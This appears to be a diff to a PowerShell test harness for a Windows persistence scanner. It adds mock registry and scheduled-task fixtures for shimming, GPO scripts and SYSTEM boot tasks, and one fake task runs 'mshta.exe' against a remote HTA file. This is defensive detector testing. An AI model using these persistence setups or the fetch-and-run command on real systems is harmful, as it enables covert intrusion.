@@ -76,6 +76,11 @@ if ($Bad) {
     $script:MockReg['HKLM:\SYSTEM\CurrentControlSet\Services\W32Time\TimeProviders\EvilTime'] = @{ DllName = 'C:\Users\Public\eviltime.dll' }
     # RunServicesOnce (legacy autorun key, still read by Windows)
     $script:MockReg["$U\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce"] = @{ Updater2 = 'C:\Users\Public\unsigned_runsvc.exe' }
+    # Application shimming (T1546.011): sdbinst.exe-installed custom compatibility fix
+    $script:MockReg["$NT\AppCompatFlags\InstalledSDB\{66666666-6666-6666-6666-666666666666}"] = @{ DatabasePath = 'C:\Users\Public\evil.sdb'; DatabaseDescription = 'Compatibility Fix' }
+    # GPO logon/startup scripts (T1037.001): normally empty outside a domain
+    $script:MockReg['HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Group Policy\Scripts\Startup\0\0'] = @{ Script = 'C:\ProgramData\gpstartup.bat'; Parameters = '' }
+    $script:MockReg["$U\Software\Microsoft\Windows\CurrentVersion\Group Policy\Scripts\Logon\0\0"] = @{ Script = 'C:\Users\Public\gplogon.vbs'; Parameters = '' }
 }
 function Get-RegValues([string]$Path) { foreach ($k in $script:MockReg.Keys) { if ($k -eq $Path) { return $script:MockReg[$k] } }; return $null }
 function Get-RegSubKeys([string]$Path) {
@@ -92,10 +97,14 @@ function Get-Sig([string]$Path) {
     [pscustomobject]@{ Exists = ($Path -notmatch 'missing'); Signed = $signed; Microsoft = ($signed -and $Path -match '(?i)[\\/]Windows[\\/]|Microsoft|^(powershell|cmd)'); MsClaim = $false; Signer = $(if ($signed) { 'Contoso Ltd' } else { '' }); Status = $(if ($signed) { L 'Signed' 'Signé' } else { L 'Unsigned' 'Non signé' }); OriginalName = $orig }
 }
 function Get-TasksData {
-    $t = @([pscustomobject]@{ Path = '\'; Name = 'Contoso Update'; Actions = @('"C:\Program Files\Contoso\update.exe" /silent'); Author = 'Contoso'; Date = '2026-01-10'; User = 'SYSTEM'; State = 'Ready' },
-           [pscustomobject]@{ Path = '\Microsoft\Windows\Defrag\'; Name = 'ScheduledDefrag'; Actions = @('C:\Windows\System32\defrag.exe -c'); Author = 'Microsoft'; Date = ''; User = 'SYSTEM'; State = 'Ready' },
-           [pscustomobject]@{ Path = '\Microsoft\Windows\Maintenance\'; Name = 'Maintenance'; Actions = @('cmd.exe /c C:\Windows\System32\maint.cmd', 'COM:{11111111-2222-3333-4444-555555555555}'); Author = 'Microsoft'; Date = ''; User = 'SYSTEM'; State = 'Ready' })
-    if ($Bad) { $t += [pscustomobject]@{ Path = '\'; Name = 'OneDrive Sync Helper'; Actions = @('mshta.exe http://203.0.113.5/a.hta'); Author = 'alice'; Date = (Get-Date).AddDays(-2).ToString('s'); User = 'alice'; State = 'Ready' } }
+    $t = @([pscustomobject]@{ Path = '\'; Name = 'Contoso Update'; Actions = @('"C:\Program Files\Contoso\update.exe" /silent'); Author = 'Contoso'; Date = '2026-01-10'; User = 'SYSTEM'; State = 'Ready'; RunLevel = 'Limited'; Triggers = @('Time') },
+           [pscustomobject]@{ Path = '\Microsoft\Windows\Defrag\'; Name = 'ScheduledDefrag'; Actions = @('C:\Windows\System32\defrag.exe -c'); Author = 'Microsoft'; Date = ''; User = 'SYSTEM'; State = 'Ready'; RunLevel = 'Highest'; Triggers = @('Boot') },
+           [pscustomobject]@{ Path = '\Microsoft\Windows\Maintenance\'; Name = 'Maintenance'; Actions = @('cmd.exe /c C:\Windows\System32\maint.cmd', 'COM:{11111111-2222-3333-4444-555555555555}'); Author = 'Microsoft'; Date = ''; User = 'SYSTEM'; State = 'Ready'; RunLevel = 'Highest'; Triggers = @('Logon') })
+    if ($Bad) {
+        $t += [pscustomobject]@{ Path = '\'; Name = 'OneDrive Sync Helper'; Actions = @('mshta.exe http://203.0.113.5/a.hta'); Author = 'alice'; Date = (Get-Date).AddDays(-2).ToString('s'); User = 'alice'; State = 'Ready'; RunLevel = 'Limited'; Triggers = @('Logon') }
+        # Scheduled task triggers (T1053.005 trigger heuristic): non-Microsoft, SYSTEM, highest run level, boot trigger
+        $t += [pscustomobject]@{ Path = '\'; Name = 'SysHelperSvc'; Actions = @('C:\Users\Public\syshelper.exe'); Author = 'Unknown'; Date = (Get-Date).AddDays(-1).ToString('s'); User = 'SYSTEM'; State = 'Ready'; RunLevel = 'Highest'; Triggers = @('Boot') }
+    }
     $t
 }
 function Get-ServicesData {
